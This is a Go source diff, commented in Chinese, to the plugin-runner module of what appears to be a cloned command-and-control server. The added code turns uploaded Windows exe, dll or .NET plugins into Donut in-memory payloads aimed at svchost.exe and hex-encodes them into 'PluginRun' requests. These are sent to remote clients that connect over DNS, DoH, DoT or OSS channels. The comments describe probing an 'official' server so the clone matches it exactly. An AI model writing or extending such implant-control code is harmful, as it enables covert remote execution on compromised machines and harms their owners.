@@ -26,12 +26,13 @@ type Module struct {
 	st   *store.Store
 	au   *httpx.Auth
 	core *core.Manager
+	vip  bool
 	Dir  string // plugins 目录
 }
 
 // New 构造模块。
-func New(st *store.Store, au *httpx.Auth, core *core.Manager, dir string) *Module {
-	return &Module{st: st, au: au, core: core, Dir: dir}
+func New(st *store.Store, au *httpx.Auth, core *core.Manager, dir string, vip bool) *Module {
+	return &Module{st: st, au: au, core: core, vip: vip, Dir: dir}
 }
 
 // Register 注册路由（注意 /runner/list 是 GET）。
@@ -114,8 +115,21 @@ func (m *Module) upload(w http.ResponseWriter, r *http.Request) {
 	httpx.OKMsg(w, "success")
 }
 
-// run 需要 core 通道把插件推给客户端执行；协议未还原前给出与原程序一致的错误。
+// run 执行 /api/runner/runplugin。
+//
+// 对齐官方/参考实现：
+//   - vip 校验（未授权回 "Not VIP License"）；
+//   - 先查客户端（不存在回 "未找到客户端"），再读插件文件；
+//   - 客户端 Tp ∈ {dns,doh,dot,oss} 一律拒绝（固定文案，与文件大小无关）；
+//   - Windows 客户端（windows_amd64/windows_386）：只接受 exe/dll/net，服务端把插件
+//     封装成 Donut 内存加载载荷（Z1=hex(Donut)，Z2 固定 svchost.exe，.net 时 Z4=true）；
+//   - 其它客户端：拒绝 exe/dll/net（"support elf,so,dylib extension"），Z1=hex(原文件)，
+//     Z2=插件名，Z4=false。
 func (m *Module) run(w http.ResponseWriter, r *http.Request) {
+	if !m.vip {
+		httpx.Fail(w, "Not VIP License")
+		return
+	}
 	// 第 120 轮实测：精确键 + 原始文本口径（`{"Id":2}` 不认 → 未找到客户端）。
 	in := struct {
 		Id         int
@@ -127,7 +141,8 @@ func (m *Module) run(w http.ResponseWriter, r *http.Request) {
 		ProcArg:    httpx.BodyStr(r, "procArg"),
 	}
 	// 顺序与原程序一致（实测）：先查客户端 → 再打开插件文件 → 再校验扩展名 → 最后发给客户端。
-	if _, err := m.st.Client(in.Id); err != nil {
+	cl, err := m.st.Client(in.Id)
+	if err != nil || cl == nil {
 		httpx.Fail(w, "未找到客户端")
 		return
 	}
@@ -138,17 +153,47 @@ func (m *Module) run(w http.ResponseWriter, r *http.Request) {
 		httpx.Fail(w, err.Error())
 		return
 	}
-	// 扩展名校验（实测，`/tmp/extprobe2.py` 打官方 8083，windows/darwin/linux 三种客户端
-	// 自报平台都一样）：
-	//   *.exe / *.dll / *.net  → "support elf,so,dylib extension"
-	//   其它后缀（*.txt、无后缀、*.SO）→ 照发不误（客户端自己 dlopen，失败就把错误透传回来）
-	// 也就是说它不是"白名单"，而是"**别的平台的插件后缀**才拦"。而且顺序是先看文件在不在，
-	// 再查后缀（`a.so` 不存在时报的是 open plugins/a.so，不是后缀错）。
-	if why := foreignExt(filepath.Ext(p)); why != "" {
-		httpx.Fail(w, why)
+	// 原版检查的是 Client.Tp（不是 OsName）：Tp ∈ {dns,doh,dot,oss} 一律拒绝
+	// （错误文案固定，即使文件小于 1MB 也回同一句）。
+	switch cl.Tp {
+	case "dns", "doh", "dot", "oss":
+		httpx.Fail(w, "OSS and DNS only allow plugins smaller than 1MB")
 		return
 	}
-	body, err := m.core.Request(in.Id, pluginReq(data, in.PluginName, in.ProcArg), nil)
+	isWin := cl.OsName == "windows_amd64" || cl.OsName == "windows_386"
+	var z1, z2, z4 string
+	if isWin {
+		ext := strings.ToLower(filepath.Ext(p))
+		if ext != ".exe" && ext != ".dll" && ext != ".net" {
+			httpx.Fail(w, "windows support exe,net,dll extension")
+			return
+		}
+		arch := "amd64"
+		if cl.OsName == "windows_386" {
+			arch = "i386"
+		}
+		payload, perr := buildPluginPayload(pluginKind(in.PluginName), arch, data)
+		if perr != nil {
+			httpx.Fail(w, perr.Error())
+			return
+		}
+		z1 = hex.EncodeToString(payload)
+		z2 = `C:\Windows\System32\svchost.exe`
+		if pluginKind(in.PluginName) == "net" {
+			z4 = "true"
+		} else {
+			z4 = "false"
+		}
+	} else {
+		if why := foreignExt(filepath.Ext(p)); why != "" {
+			httpx.Fail(w, why)
+			return
+		}
+		z1 = hex.EncodeToString(data)
+		z2 = in.PluginName
+		z4 = "false"
+	}
+	body, err := m.core.Request(in.Id, pluginReqPayload(z1, z2, in.ProcArg, z4), nil)
 	if err != nil {
 		httpx.Fail(w, ErrOffline)
 		return
@@ -156,10 +201,7 @@ func (m *Module) run(w http.ResponseWriter, r *http.Request) {
 	// 客户端把插件执行结果回在响应正文里（第 132 轮用 fakeclient 逐种 reply + 真
 	// amd64 客户端复测官方 8083）：
 	//   · 以 `ERROR://` 开头 → code=-1, message=去掉前缀后的原文；
-	//   · 其它一律 code=0, message=ok, result=正文原样字符串（空串、换行、
-	//     多行加载器 stderr、甚至 `ERROR:` 单冒号前缀都是成功结果）。
-	// 之前这里按 `ERROR:` 也判错、并把普通正文回成 `the client connect error`，
-	// 是第 49 轮拿 fakeclient 默认 JSON reply 时误判的口径。
+	//   · 其它一律 code=0, message=ok, result=正文原样字符串。
 	if t, ok := strings.CutPrefix(string(body), "ERROR://"); ok {
 		httpx.Fail(w, t)
 		return
@@ -180,14 +222,14 @@ func foreignExt(ext string) string {
 // ErrOffline 与 remote 模块同一文案。
 const ErrOffline = "connection error"
 
-// pluginReq 构造插件执行请求。抓包实录（capplug.py 打官方 8083）：
+// pluginReqPayload 构造插件执行请求。抓包实录（capplug.py 打官方 8083）：
 //
 //	{"ConnType":"v","Host":"v","RemoteAddr":"v","Req":{"Pass":"v","Type":"PluginRun",
-//	 "File":null,"Z1":"<插件字节的 hex>","Z2":"<文件名>","Z3":"<procArg>",
-//	 "Z4":"false","Z5":""},"Option":{"Timeout":5000000000}}
+//	 "File":null,"Z1":"<载荷字节的 hex>","Z2":"<目标进程/插件名>","Z3":"<procArg>",
+//	 "Z4":"true|false","Z5":""},"Option":{"Timeout":5000000000}}
 //
 // 注意 Type 是 `PluginRun`（不是 plugin）、插件内容走 **Z1 的 hex 字符串**、File 是 null。
-func pluginReq(data []byte, name, procArg string) []byte {
+func pluginReqPayload(z1, z2, procArg, z4 string) []byte {
 	var f struct {
 		ConnType   string `json:"ConnType"`
 		Host       string `json:"Host"`
@@ -210,10 +252,10 @@ func pluginReq(data []byte, name, procArg string) []byte {
 	f.ConnType, f.Host, f.RemoteAddr = "v", "v", "v"
 	f.Req.Pass, f.Req.Type = "v", "PluginRun"
 	f.Req.File = nil
-	f.Req.Z1 = hex.EncodeToString(data)
-	f.Req.Z2 = name
+	f.Req.Z1 = z1
+	f.Req.Z2 = z2
 	f.Req.Z3 = procArg
-	f.Req.Z4 = "false"
+	f.Req.Z4 = z4
 	f.Option.Timeout = 5e9
 	b, _ := json.Marshal(f)
 	return b
